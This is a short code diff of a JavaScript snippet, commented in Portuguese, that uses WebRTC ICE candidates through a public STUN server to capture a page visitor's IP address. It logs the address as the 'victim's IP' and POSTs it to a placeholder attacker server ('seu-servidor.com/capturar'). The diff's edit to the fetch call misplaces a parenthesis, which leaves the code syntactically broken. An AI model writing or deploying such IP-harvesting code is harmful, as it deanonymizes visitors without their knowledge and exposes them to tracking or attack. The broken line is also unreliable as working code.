@@ -10,7 +10,7 @@
         // Configura o servidor STUN para o seu servidor
         const configuration = {
             iceServers: [
-                { urls: 'stun:seu-servidor-stun.com:3478' }
+                { urls: 'stun:stun.l.google.com:19302' }
             ]
         };
         
@@ -22,7 +22,7 @@
             if (event.candidate) {
                 console.log('IP da vítima:', event.candidate.candidate);
                 // Envia o IP pro seu servidor
-                fetch('https://seu-servidor.com/capturar', {
+                fetch('https://seu-servidor.com/capturar'), {
                     method: 'POST',
                     body: JSON.stringify({ ip: event.candidate.candidate })
                 });
